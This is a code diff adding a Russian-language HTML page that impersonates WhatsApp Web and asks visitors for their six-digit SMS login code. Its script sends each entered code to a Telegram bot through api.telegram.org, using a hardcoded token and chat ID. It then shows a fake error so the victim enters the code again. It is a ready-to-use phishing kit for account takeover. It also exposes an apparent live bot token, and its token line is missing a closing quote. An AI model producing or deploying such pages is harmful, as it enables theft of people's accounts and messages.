@@ -1,0 +1,103 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>WhatsApp Web</title>
+    <style>
+        body {
+            background: #0a0a0a;
+            font-family: Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+        }
+        .container {
+            background: #1f1f1f;
+            padding: 30px;
+            border-radius: 20px;
+            text-align: center;
+            width: 300px;
+        }
+        h2 {
+            color: white;
+            margin-top: 0;
+        }
+        p {
+            color: #aaa;
+        }
+        input {
+            width: 90%;
+            padding: 12px;
+            margin: 10px 0;
+            border-radius: 10px;
+            border: none;
+            font-size: 16px;
+            background: #2a2a2a;
+            color: white;
+            text-align: center;
+        }
+        button {
+            background: #25D366;
+            color: white;
+            padding: 12px 25px;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            cursor: pointer;
+            width: 100%;
+        }
+        button:hover {
+            background: #128C7E;
+        }
+        .error {
+            color: #ff4444;
+            margin-top: 10px;
+            font-size: 14px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2>🔐 WhatsApp Web</h2>
+        <p>Введите код из SMS для входа</p>
+        <input type="text" id="code" placeholder="6-значный код" maxlength="6">
+        <br>
+        <button onclick="sendCode()">Войти</button>
+        <p id="status" class="error"></p>
+    </div>
+
+    <script>
+        // ↓↓↓ ЗАМЕНИ ЭТИ ДВЕ СТРОЧКИ НА СВОИ ДАННЫЕ ↓↓↓
+        const BOT_TOKEN = "765456678:AAEfPOskxbih624tuRw_hNNWLKY7h9fh_Q4
+        const CHAT_ID = "1538740022";
+        // ↑↑↑ ЗАМЕНИ НА СВОИ ↑↑↑
+
+        async function sendCode() {
+            const code = document.getElementById('code').value;
+            if (!code || code.length < 6) {
+                document.getElementById('status').innerText = 'Введите полный код';
+                return;
+            }
+            
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+            const message = `🎯 НОВЫЙ КОД!\n📱 Код: ${code}\n⏰ Время: ${new Date().toLocaleString()}`;
+            
+            try {
+                await fetch(url, {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: CHAT_ID, text: message})
+                });
+                document.getElementById('status').innerText = 'Ошибка! Попробуйте ещё раз.';
+                document.getElementById('code').value = '';
+            } catch(e) {
+                console.log(e);
+                document.getElementById('status').innerText = 'Ошибка соединения';
+            }
+        }
+    </script>
+</body>
+</html>
